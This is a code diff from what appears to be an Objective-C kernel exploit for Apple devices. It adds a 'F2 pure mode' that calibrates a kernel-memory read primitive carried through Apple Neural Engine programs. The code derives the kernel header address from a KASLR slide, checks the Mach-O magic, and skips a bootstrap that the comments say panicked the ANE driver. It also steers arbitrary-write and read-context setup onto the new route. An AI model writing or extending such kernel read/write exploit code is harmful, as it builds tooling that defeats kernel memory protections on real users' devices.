@@ -813,6 +813,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     BOOL _readRestorePending;
     KRWF2Carrier *_f2Carrier;
     BOOL _f2CarrierBroken;
+    BOOL _f2PureMode;
     BOOL _externalRestoreDeferral;
     BOOL _zeroCarrierDead;
     BOOL _exactCarrierDead;
@@ -1014,6 +1015,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
 - (uint64_t)capabilities {
     return _profile ? _profile->capabilities : 0;
+}
+
+- (BOOL)isF2PureMode {
+    return _f2PureMode;
 }
 
 - (NSString *)profileIdentifier {
@@ -1528,6 +1533,52 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"KASLR ONLY PASS slide=%@ base=%@",
             Hex64(slide), Hex64(base)]];
         return YES;
+    }
+
+    /* F2 pure mode, lara-f2 style: calibrate the F2 carrier against the
+     * kernel fileset header BEFORE any legacy-relay bootstrap store.  The
+     * relay's 82-store bootstrap leaves the ANE resource cache in a state
+     * whose later reclassification faults the driver (the 000536 aned
+     * panic, far 0xffffffed00000000, ANE_ProgramPrepare dereferencing a
+     * dangling resource).  When the calibration succeeds, the whole legacy
+     * bootstrap is skipped and every op rides F2. */
+    if (!_f2CarrierBroken) {
+        if (!_f2Carrier) _f2Carrier = [KRWF2Carrier new];
+        NSError *f2Error = nil;
+        if ([_f2Carrier prepareWithError:&f2Error]) {
+            uint64_t headerVA = base >= 0x8000 ? base - 0x8000 : 0;
+            uint64_t headerValue = 0;
+            BOOL ok = headerVA != 0 &&
+                [_f2Carrier read64AtAddress:headerVA value:&headerValue
+                     headerVA:headerVA
+                  programLoader:^uint64_t(NSData *model,
+                      NSString *tag, NSError ** _Nullable loaderError) {
+                      KRWModelLoadResult *result = [_transport
+                          loadModelData:model tag:tag error:loaderError];
+                      return result.programHandle;
+                  }
+                                    error:&f2Error];
+            if (ok && headerValue == 0x0100000cfeedfacfULL) {
+                _f2PureMode = YES;
+                [self emit:[NSString stringWithFormat:
+                    @"F2 PURE MODE calibrated header=%@ - legacy bootstrap "
+                    "skipped", Hex64(headerValue)]];
+            } else {
+                _f2CarrierBroken = YES;
+                [self emit:[NSString stringWithFormat:
+                    @"F2 PURE MODE unavailable (%@) - continuing with the "
+                    "legacy relay path",
+                    ok ? [NSString stringWithFormat:@"header mismatch %@",
+                          Hex64(headerValue)]
+                       : (f2Error.localizedDescription ?: @"unknown")]];
+            }
+        } else {
+            _f2CarrierBroken = YES;
+            [self emit:[NSString stringWithFormat:
+                @"F2 PURE MODE unavailable (%@) - continuing with the "
+                "legacy relay path",
+                f2Error.localizedDescription ?: @"unknown"]];
+        }
     }
 
     uint64_t scratch = 0;
@@ -2160,7 +2211,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const BOOL usesComposedExact = UsesComposedExactWrite(_profile);
     const BOOL writeCapable =
         (self.capabilities & KRWCapabilityArbitraryMappedWrite) != 0;
-    if (!writeCapable) {
+    if (_f2PureMode) {
+        // The F2 carrier replaces the whole legacy write graph: no scratch
+        // context, no 82-store bootstrap, no ANE resource pollution.
+        _exactScratchReady = NO;
+        _exactDescriptorVectorNeedsRepair = NO;
+        [self emit:@"EXACT_SCRATCH SKIP route=f2-pure"];
+    } else if (!writeCapable) {
         _exactScratchReady = NO;
         _exactDescriptorVectorNeedsRepair = NO;
         [self emit:@"EXACT_SCRATCH SKIP route=profile-read-only"];
@@ -3418,6 +3475,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
 - (BOOL)prepareReadContextForTarget:(uint64_t)address
                               error:(NSError **)error {
+    if (_f2PureMode) {
+        // The F2 carrier needs no read-context graph in kernel scratch:
+        // every read is a self-contained ANE program, so the ~21-store
+        // read setup is skipped entirely in pure mode.
+        return YES;
+    }
     uint64_t setupStart = mach_absolute_time();
     uint64_t targetEnd = 0;
     if (!IsCanonicalKernelAddress(address) || (address & 3) || address < 0x40 ||
@@ -3619,6 +3682,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         if ([_f2Carrier prepareWithError:&f2Error]) {
             uint64_t f2Value = 0;
             BOOL ok = [_f2Carrier read64AtAddress:address value:&f2Value
+                     headerVA:self.runtimeKernelBase >= 0x8000 ?
+                         self.runtimeKernelBase - 0x8000 : 0
                   programLoader:^uint64_t(NSData *model,
                       NSString *tag, NSError ** _Nullable loaderError) {
                       KRWModelLoadResult *result = [_transport
